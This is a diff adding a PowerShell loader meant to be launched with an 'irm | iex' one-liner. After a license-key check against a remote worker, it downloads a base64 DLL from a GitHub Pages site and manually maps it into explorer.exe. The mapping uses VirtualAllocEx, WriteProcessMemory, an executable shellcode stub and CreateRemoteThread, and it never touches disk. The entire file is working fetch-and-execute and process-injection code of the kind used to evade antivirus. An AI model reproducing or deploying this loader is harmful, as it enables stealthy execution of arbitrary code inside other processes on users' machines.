@@ -1,0 +1,340 @@
+# One-line loader:  irm https://lioeakoala-beep.github.io/web/fileless/run.ps1 | iex
+# No EXE on disk. The payload DLL exists only as base64 in memory and is
+# manually mapped into explorer.exe. This PowerShell process exits when done.
+param([string]$Key = $env:ASTA_KEY)
+
+$ErrorActionPreference = 'Stop'
+
+# Stamped by build_fileless_web.ps1 - change these for your own GitHub Pages site.
+$BaseUrl = 'https://lioeakoala-beep.github.io/web/fileless'
+$Worker  = 'https://asta-licensing.nestaware.workers.dev'
+$PubHex  = 'eddad650282a1c5abed7e1fc73a772fc73048c3d660a021cb3dfc3bf72ede6218460e7c31dd2f34355b4d4355abfe80eceec2e601fce010458719c3ad073faa3'
+
+function Stop-Loader([string]$Message) {
+    Write-Host "[fileless] $Message" -ForegroundColor Red
+    Start-Sleep -Seconds 2
+    exit 1
+}
+
+# ---------------------------------------------------------------------------
+# 1. Key check - worker returns an ECDSA-P256 signed verdict.
+# ---------------------------------------------------------------------------
+if ([string]::IsNullOrWhiteSpace($Key)) {
+    $Key = Read-Host 'License key'
+}
+if ([string]::IsNullOrWhiteSpace($Key)) { Stop-Loader 'No key supplied.' }
+
+try {
+    $cs = Get-CimInstance Win32_ComputerSystemProduct -ErrorAction Stop
+    $hwid = [string]$cs.UUID
+} catch {
+    try { $hwid = [string](Get-CimInstance Win32_BaseBoard -ErrorAction Stop).SerialNumber } catch { $hwid = 'unknown' }
+}
+if ([string]::IsNullOrWhiteSpace($hwid)) { $hwid = 'unknown' }
+
+$body = @{ key = $Key; hwid = $hwid } | ConvertTo-Json -Compress
+try {
+    $reply = Invoke-RestMethod -Method Post -Uri "$Worker/validate" `
+        -Body $body -ContentType 'application/json' -TimeoutSec 20 -ErrorAction Stop
+} catch {
+    Stop-Loader "Key check failed: $($_.Exception.Message)"
+}
+if (-not $reply.payload -or -not $reply.sig) { Stop-Loader 'Malformed key response.' }
+
+function Convert-RawSigToDer([byte[]]$Raw) {
+    if ($Raw.Length -ne 64) { throw 'Bad signature length.' }
+    $r = [byte[]]$Raw[0..31]
+    $s = [byte[]]$Raw[32..63]
+    function Strip-Lead([byte[]]$B) {
+        $i = 0
+        while ($i -lt $B.Length - 1 -and $B[$i] -eq 0) { $i++ }
+        return ,([byte[]]$B[$i..($B.Length - 1)])
+    }
+    $r = Strip-Lead $r
+    $s = Strip-Lead $s
+    if ($r[0] -band 0x80) { $r = [byte[]](@(0) + $r) }
+    if ($s[0] -band 0x80) { $s = [byte[]](@(0) + $s) }
+    $der = New-Object System.Collections.Generic.List[byte]
+    [void]$der.Add(0x30)
+    [void]$der.Add([byte](4 + $r.Length + $s.Length))
+    [void]$der.Add(0x02); [void]$der.Add([byte]$r.Length); $r | ForEach-Object { [void]$der.Add($_) }
+    [void]$der.Add(0x02); [void]$der.Add([byte]$s.Length); $s | ForEach-Object { [void]$der.Add($_) }
+    return ,$der.ToArray()
+}
+
+try {
+    $sigRaw = [Convert]::FromBase64String(($reply.sig -replace '-', '+' -replace '_', '/').PadRight(
+        (($reply.sig -replace '-', '+' -replace '_', '/').Length + 3) -band -4, '='))
+    # WebCrypto emits raw P-256 r||s; .NET ECDsa.VerifyData accepts it as-is.
+    $curve = [Security.Cryptography.ECCurve]::CreateFromFriendlyName('nistP256')
+    $ec = [Security.Cryptography.ECDsa]::Create($curve)
+    $qx = [byte[]]::new(32)
+    $qy = [byte[]]::new(32)
+    for ($i = 0; $i -lt 32; $i++) {
+        $qx[$i] = [Convert]::ToByte($PubHex.Substring($i * 2, 2), 16)
+        $qy[$i] = [Convert]::ToByte($PubHex.Substring(($i + 32) * 2, 2), 16)
+    }
+    $q = New-Object System.Security.Cryptography.ECPoint
+    $q.X = $qx
+    $q.Y = $qy
+    $ec.ImportParameters([Security.Cryptography.ECParameters]@{
+        Curve = $curve
+        Q = $q
+    })
+    $signed = [Text.Encoding]::UTF8.GetBytes([string]$reply.payload)
+    if (-not $ec.VerifyData($signed, $sigRaw, [Security.Cryptography.HashAlgorithmName]::SHA256)) {
+        Stop-Loader 'Key signature rejected.'
+    }
+    $verdict = [string]$reply.payload | ConvertFrom-Json
+    if (-not $verdict.ok) { Stop-Loader "Key denied: $($verdict.reason)" }
+    if ($verdict.expiresUtc -ne $null -and [string]$verdict.expiresUtc -ne '0') {
+        $rawExp = [string]$verdict.expiresUtc
+        if ($rawExp -match '^\d+$') {
+            $exp = [DateTimeOffset]::FromUnixTimeSeconds([long]$rawExp).UtcDateTime
+        } else {
+            $exp = [DateTime]::Parse($rawExp).ToUniversalTime()
+        }
+        if ($exp -lt [DateTime]::UtcNow) { Stop-Loader 'Key expired.' }
+    }
+    Write-Host "[fileless] key accepted ($($verdict.role))" -ForegroundColor Green
+} catch {
+    Stop-Loader "Key verification error: $($_.Exception.Message)"
+}
+
+# ---------------------------------------------------------------------------
+# 2. Payload - base64 text from the same static site, never written to disk.
+# ---------------------------------------------------------------------------
+try {
+    $resp = Invoke-WebRequest -Uri "$BaseUrl/payload.b64" -UseBasicParsing -TimeoutSec 60 -ErrorAction Stop
+    $raw = $resp.Content
+    # PowerShell 5.1 hands back a byte[] for unknown MIME types like .b64.
+    if ($raw -is [byte[]]) { $raw = [Text.Encoding]::UTF8.GetString($raw) }
+    $pe = [Convert]::FromBase64String(($raw -replace '\s', ''))
+    if ($pe.Length -lt 2048) { throw 'payload too small' }
+    Write-Host "[fileless] payload in memory: $($pe.Length) bytes" -ForegroundColor Cyan
+} catch {
+    Stop-Loader "Payload fetch failed: $($_.Exception.Message)"
+}
+
+# ---------------------------------------------------------------------------
+# 3. In-memory manual map into explorer.exe, then exit PowerShell.
+# ---------------------------------------------------------------------------
+Add-Type -TypeDefinition @"
+using System;
+using System.Diagnostics;
+using System.Runtime.InteropServices;
+
+public static class GhostMap
+{
+    [DllImport("kernel32.dll", CharSet=CharSet.Ansi, SetLastError=true)]
+    static extern IntPtr LoadLibraryA(string name);
+    [DllImport("kernel32.dll", CharSet=CharSet.Ansi, SetLastError=true)]
+    static extern IntPtr GetProcAddress(IntPtr h, string name);
+    [DllImport("kernel32.dll", SetLastError=true)]
+    static extern IntPtr OpenProcess(uint access, bool inherit, int pid);
+    [DllImport("kernel32.dll", SetLastError=true)]
+    static extern bool CloseHandle(IntPtr h);
+    [DllImport("kernel32.dll", SetLastError=true)]
+    static extern IntPtr VirtualAllocEx(IntPtr p, IntPtr addr, UIntPtr size, uint alloc, uint prot);
+    [DllImport("kernel32.dll", SetLastError=true)]
+    static extern bool WriteProcessMemory(IntPtr p, IntPtr addr, byte[] buf, UIntPtr size, out UIntPtr written);
+    [DllImport("kernel32.dll", SetLastError=true)]
+    static extern bool VirtualProtectEx(IntPtr p, IntPtr addr, UIntPtr size, uint prot, out uint old);
+    [DllImport("kernel32.dll", SetLastError=true)]
+    static extern bool FlushInstructionCache(IntPtr p, IntPtr addr, UIntPtr size);
+    [DllImport("kernel32.dll", SetLastError=true)]
+    static extern IntPtr CreateRemoteThread(IntPtr p, IntPtr sa, UIntPtr stack, IntPtr start, IntPtr param, uint flags, out IntPtr tid);
+
+    static ushort U16(byte[] b, int o) { return BitConverter.ToUInt16(b, o); }
+    static uint U32(byte[] b, int o) { return BitConverter.ToUInt32(b, o); }
+    static ulong U64(byte[] b, int o) { return BitConverter.ToUInt64(b, o); }
+
+    static void W32(byte[] b, int o, uint v) { Buffer.BlockCopy(BitConverter.GetBytes(v), 0, b, o, 4); }
+    static void W64(byte[] b, int o, ulong v) { Buffer.BlockCopy(BitConverter.GetBytes(v), 0, b, o, 8); }
+
+    public static string Map(byte[] pe, string procName)
+    {
+        int e_lfanew = (int)U32(pe, 0x3c);
+        if (U16(pe, e_lfanew) != 0x4550) throw new Exception("not a PE image");
+        int coff = e_lfanew + 4;
+        ushort sections = U16(pe, coff + 2);
+        ushort optSize = U16(pe, coff + 16);
+        int opt = coff + 20;
+        if (U16(pe, opt) != 0x20b) throw new Exception("x64 image required");
+        ulong imageBase = U64(pe, opt + 24);
+        uint sizeOfImage = U32(pe, opt + 56);
+        uint sizeOfHeaders = U32(pe, opt + 60);
+        uint entryRva = U32(pe, opt + 16);
+
+        byte[] image = new byte[sizeOfImage];
+        Buffer.BlockCopy(pe, 0, image, 0, (int)Math.Min(sizeOfHeaders, (uint)pe.Length));
+
+        int secTab = opt + optSize;
+        for (int i = 0; i < sections; i++)
+        {
+            int s = secTab + i * 40;
+            uint vsize = U32(pe, s + 8);
+            uint va = U32(pe, s + 12);
+            uint rawSize = U32(pe, s + 16);
+            uint rawPtr = U32(pe, s + 20);
+            uint copy = Math.Min(rawSize, vsize);
+            if (rawPtr + copy > (uint)pe.Length || va + copy > sizeOfImage) continue;
+            Buffer.BlockCopy(pe, (int)rawPtr, image, (int)va, (int)copy);
+        }
+
+        // Base relocations (directory 5).
+        uint relocRva = U32(pe, opt + 112 + 5 * 8);
+        uint relocSize = U32(pe, opt + 112 + 5 * 8 + 4);
+        ulong delta = 0; // allocated base is chosen at runtime; patched below after allocation
+        if (relocRva != 0 && relocSize != 0)
+        {
+            int p = (int)relocRva, end = (int)(relocRva + relocSize);
+            while (p + 8 <= end)
+            {
+                uint page = U32(image, p);
+                uint block = U32(image, p + 4);
+                if (block < 10 || p + block > end) break;
+                int q = p + 8;
+                while (q + 2 <= p + (int)block)
+                {
+                    ushort e = U16(image, q);
+                    int type = e >> 12, off = e & 0xfff;
+                    int target = (int)(page + (uint)off);
+                    if (type == 10 && target + 8 <= image.Length)
+                        W64(image, target, U64(image, target) + delta);
+                    else if (type == 3 && target + 4 <= image.Length)
+                        W32(image, target, U32(image, target) + (uint)delta);
+                    else if (type != 0) throw new Exception("unknown reloc type " + type);
+                    q += 2;
+                }
+                p += (int)block;
+            }
+        }
+
+        // Imports (directory 1). Resolved in this process; system DLL bases are
+        // identical across processes in a session, so the IAT is valid remotely.
+        uint importRva = U32(pe, opt + 112 + 1 * 8);
+        if (importRva != 0)
+        {
+            int d = (int)importRva;
+            while (d + 20 <= image.Length)
+            {
+                uint oft = U32(image, d), nameRva = U32(image, d + 12), ft = U32(image, d + 16);
+                if (oft == 0 && nameRva == 0 && ft == 0) break;
+                if (nameRva == 0 || nameRva >= (uint)image.Length) break;
+                int ns = (int)nameRva;
+                while (ns < image.Length && image[ns] != 0) ns++;
+                string dll = System.Text.Encoding.ASCII.GetString(image, (int)nameRva, ns - (int)nameRva);
+                IntPtr mod = LoadLibraryA(dll);
+                if (mod == IntPtr.Zero) throw new Exception("LoadLibrary failed: " + dll);
+                int thunk = (int)(oft != 0 ? oft : ft);
+                int write = (int)ft;
+                while (thunk + 8 <= image.Length)
+                {
+                    ulong v = U64(image, thunk);
+                    if (v == 0) break;
+                    IntPtr addr;
+                    if ((v & 0x8000000000000000UL) != 0)
+                    {
+                        addr = GetProcAddress(mod, "#" + (v & 0xffff).ToString());
+                    }
+                    else
+                    {
+                        int nb = (int)v + 2;
+                        while (nb < image.Length && image[nb] != 0) nb++;
+                        string fn = System.Text.Encoding.ASCII.GetString(image, (int)v + 2, nb - ((int)v + 2));
+                        addr = GetProcAddress(mod, fn);
+                    }
+                    if (addr == IntPtr.Zero) throw new Exception("GetProcAddress failed in " + dll);
+                    W64(image, write, (ulong)addr.ToInt64());
+                    thunk += 8; write += 8;
+                }
+                d += 20;
+            }
+        }
+
+        Process[] procs = Process.GetProcessesByName(procName);
+        if (procs.Length == 0) throw new Exception(procName + " is not running");
+        int pid = procs[0].Id;
+        IntPtr h = OpenProcess(0x000F, false, pid); // CREATE_THREAD|QUERY|VM_OP|VM_READ|VM_WRITE
+        if (h == IntPtr.Zero) throw new Exception("OpenProcess failed: " + Marshal.GetLastWin32Error());
+
+        IntPtr remote = VirtualAllocEx(h, IntPtr.Zero, (UIntPtr)sizeOfImage, 0x1000, 0x04);
+        if (remote == IntPtr.Zero) throw new Exception("VirtualAllocEx failed");
+        ulong newBase = (ulong)remote.ToInt64();
+        delta = newBase - imageBase;
+
+        // Re-apply relocations now that the real delta is known.
+        if (relocRva != 0 && relocSize != 0)
+        {
+            int p = (int)relocRva, end = (int)(relocRva + relocSize);
+            while (p + 8 <= end)
+            {
+                uint page = U32(image, p);
+                uint block = U32(image, p + 4);
+                if (block < 10 || p + block > end) break;
+                int q = p + 8;
+                while (q + 2 <= p + (int)block)
+                {
+                    ushort e = U16(image, q);
+                    int type = e >> 12, off = e & 0xfff;
+                    int target = (int)(page + (uint)off);
+                    if (type == 10 && target + 8 <= image.Length)
+                        W64(image, target, U64(image, target) + delta);
+                    else if (type == 3 && target + 4 <= image.Length)
+                        W32(image, target, U32(image, target) + (uint)delta);
+                    q += 2;
+                }
+                p += (int)block;
+            }
+        }
+
+        UIntPtr written;
+        if (!WriteProcessMemory(h, remote, image, (UIntPtr)image.Length, out written))
+            throw new Exception("WriteProcessMemory failed");
+
+        for (int i = 0; i < sections; i++)
+        {
+            int s = secTab + i * 40;
+            uint va = U32(pe, s + 12), vsize = U32(pe, s + 8), chars = U32(pe, s + 36);
+            uint prot;
+            if ((chars & 0x20000000u) != 0) prot = (chars & 0x80000000u) != 0 ? 0x30u : 0x20u; // EXECUTE
+            else prot = (chars & 0x80000000u) != 0 ? 0x04u : 0x20u;                            // RW / RO
+            uint old;
+            IntPtr addr = new IntPtr(remote.ToInt64() + va);
+            VirtualProtectEx(h, addr, (UIntPtr)vsize, prot, out old);
+        }
+        FlushInstructionCache(h, remote, (UIntPtr)image.Length);
+
+        // Stub: DllMain(imageBase, DLL_PROCESS_ATTACH=1, NULL) then return.
+        byte[] stub = new byte[31];
+        stub[0] = 0x48; stub[1] = 0xB8; Buffer.BlockCopy(BitConverter.GetBytes(newBase + entryRva), 0, stub, 2, 8);
+        stub[10] = 0x48; stub[11] = 0xB9; Buffer.BlockCopy(BitConverter.GetBytes(newBase), 0, stub, 12, 8);
+        stub[20] = 0xBA; stub[21] = 1;
+        stub[25] = 0x45; stub[26] = 0x31; stub[27] = 0xC0;
+        stub[28] = 0xFF; stub[29] = 0xD0;
+        stub[30] = 0xC3;
+        IntPtr stubAddr = VirtualAllocEx(h, IntPtr.Zero, (UIntPtr)64, 0x1000, 0x40);
+        if (stubAddr == IntPtr.Zero) throw new Exception("stub allocation failed");
+        if (!WriteProcessMemory(h, stubAddr, stub, (UIntPtr)stub.Length, out written))
+            throw new Exception("stub write failed");
+
+        IntPtr tid;
+        IntPtr thread = CreateRemoteThread(h, IntPtr.Zero, UIntPtr.Zero, stubAddr, IntPtr.Zero, 0, out tid);
+        if (thread == IntPtr.Zero) throw new Exception("CreateRemoteThread failed: " + Marshal.GetLastWin32Error());
+        CloseHandle(thread);
+        CloseHandle(h);
+        return "mapped into " + procName + " pid " + pid + " at 0x" + newBase.ToString("X16");
+    }
+}
+"@ -Language CSharp
+
+try {
+    $result = [GhostMap]::Map($pe, 'explorer')
+    Write-Host "[fileless] $result" -ForegroundColor Green
+} catch {
+    Stop-Loader "Map failed: $($_.Exception.Message)"
+}
+
+# Payload is resident in explorer; PowerShell's job is finished.
+exit 0
